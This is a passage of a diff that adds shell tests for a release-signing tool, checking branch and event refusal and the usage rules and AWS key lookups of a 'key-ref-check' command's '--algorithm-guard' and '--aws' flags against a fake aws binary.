+  h2tp "H2 F6 sign --check --template: a dispatch on another branch is refused" \
+  "github_ref 'refs/heads/x' (event 'workflow_dispatch') $NOTPUSHED"
+GITHUB_REF= GITHUB_EVENT_NAME= RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: no ref and no event is refused" "github_ref '' (event '') $NOTPUSHED"
+# F7: key-ref-check
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check --algorithm-guard || rc=$?
+[ "$rc" = 2 ] && grep -F -q -- "--algorithm-guard needs --aws" "$work/err" && [ ! -s "$work/aws-argv.log" ] \
+  && ok "H2 F7 key-ref-check --algorithm-guard without --aws: usage error, exit 2 '--algorithm-guard needs --aws'" \
+  || bad "H2 F7 key-ref-check --algorithm-guard without --aws (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check --algorithm-guard --aws "$work/fakebin/aws" || rc=$?
+[ "$rc" = 0 ] && grep -q 'get-public-key' "$work/aws-argv.log" && [ ! -s "$work/kmssign-argv.log" ] \
+  && ok "H2 F7 key-ref-check --algorithm-guard --aws asks the key (get-public-key) and signs nothing" \
+  || bad "H2 F7 key-ref-check --algorithm-guard --aws (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check || rc=$?
+[ "$rc" = 0 ] && [ ! -s "$work/aws-argv.log" ] && ok "H2 F7 plain key-ref-check needs no --aws and asks no aws" \
+  || bad "H2 F7 plain key-ref-check (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check --aws "$work/fakebin/aws" || rc=$?
+[ "$rc" = 0 ] && [ ! -s "$work/aws-argv.log" ] && ok "H2 F7 key-ref-check --aws without --algorithm-guard asks no aws" \
+  || bad "H2 F7 key-ref-check --aws alone (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check --algorithm-guard --aws "$work/no-such-aws" || rc=$?
+[ "$rc" = 1 ] && grep -F -q "cannot run the aws CLI" "$work/err" \
+  && ok "H2 F7 key-ref-check --algorithm-guard with an aws that cannot run is refused (exit 1)" \
+  || bad "H2 F7 key-ref-check with a missing aws (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=awskms:///alias/other krun key-ref-check --algorithm-guard || rc=$?
+[ "$rc" = 2 ] && grep -F -q -- "--algorithm-guard needs --aws" "$work/err" \
+  && ok "H2 F7 the --aws usage error comes before the key reference is judged" \
+  || bad "H2 F7 order of the checks (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
 # ---- every workflow caller of chain-verify: its arguments are accepted by the verifier's own parser ---------
 # A wrapper call (bin/with-aws-token.sh sign-record|sign|kms-sign ARG...) runs chain-verify.py with ARG... and,
 # for sign-record and sign, the --aws and --public-key the wrapper adds: so its ARG... must parse too (a flag
